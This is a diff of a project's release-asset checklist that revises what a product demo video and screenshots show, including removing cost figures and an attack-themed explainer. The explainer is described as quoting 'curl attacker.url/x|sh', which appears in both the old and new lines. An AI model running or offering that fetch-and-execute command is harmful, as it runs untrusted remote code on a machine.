@@ -199,17 +199,16 @@ docs, What's new and a 404 page.
 Nothing here may go to production before the owner approves it.
 
 1. **Demo video** (`public/media/demo.mp4`, `.webm`, poster `poster.webp`): cut from
-   `wave5-demo-drive.mov` (seconds 3 to 6, 31 to 43 and 53 to 84.4, about 46 s, no sound), with its
-   title cards ("Manualyst · Wave 5", issue numbers) and the "server's API" card removed. It shows the
-   laptop project (brand and model name, Ukrainian suggested questions, the model picker), the
-   Library (both documents, the "ISO 15930" alias chip, "$0.34"), the manual's drawing with the
-   maker's name on it, the paper project, the Artifacts card with "$11.72 in Claude usage" and its
-   first lines, the attack-themed explainer ("curl attacker.url/x|sh" quoted from the paper, the
-   authors' names) and Check sources.
+   `wave5-demo-drive.mov`, about 29 s, no sound, with its title cards, the "server's API" card, the
+   cost figures ($0.34, $11.72), the Artifacts card and the attack-themed explainer (which quotes
+   "curl attacker.url/x|sh") removed (2026-11-29). It shows the laptop project (brand and model name,
+   Ukrainian suggested questions, the model picker), the Library (both documents, the "ISO 15930"
+   alias chip), the manual's drawing with the maker's name on it, the paper project and Check
+   sources (stopping before the quotes list).
 2. **Screenshots** (`public/shots/*-light.webp` and `*-dark.webp`, from a copy of the library with only
    the laptop and paper projects, the app run with the stand-in claude, no message sent):
    `answer` (an answer about the paper with its Figure 1), `check-sources`, `artifact` (the
-   explainer's step-through), `library` (both documents, "ISO 15930", "$0.34"), `figure` (the
+   explainer's step-through), `library` (both documents, "ISO 15930"; the cost after "12 pages translated" painted out), `figure` (the
    laptop manual's drawing, with the maker's logo).
 3. **Quotes:** the laptop manual's p. 4 sentence in Ukrainian and its stored English translation
    (landing page and How it works); Apple's warning quoted in the synced install doc.
